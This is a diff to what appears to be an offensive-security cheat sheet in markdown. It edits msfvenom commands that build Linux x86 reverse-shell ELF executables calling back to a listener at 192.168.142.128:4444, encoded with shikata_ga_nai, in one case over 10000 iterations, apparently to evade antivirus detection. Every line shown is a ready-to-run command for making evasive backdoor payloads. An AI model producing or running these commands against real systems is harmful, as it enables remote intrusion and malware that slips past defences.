@@ -286,12 +286,12 @@ msfvenom -p linux/x86/shell/reverse-tcp LHOST=192.168.142.128 LPORT=4444 --platf
 ## With Encoders ##
 
 ```bash
-msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -e x86/shikata_ga_nai -o viirus_encoders.elf
+msfvenom -p linux/x86/shell/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -e x86/shikata_ga_nai -o viirus_encoders.elf
 ```
 ## Iteration Value Add ##
 
 ```bash
-msfvenom -p linux/x86/shell_reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -e x86/shikata_ga_nai -i 10000 -o viirus_encoders_iteration.elf
+msfvenom -p linux/x86/shell/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -e x86/shikata_ga_nai -i 10000 -o viirus_encoders_iteration.elf
 ```
 
 ## 2. Windows ##
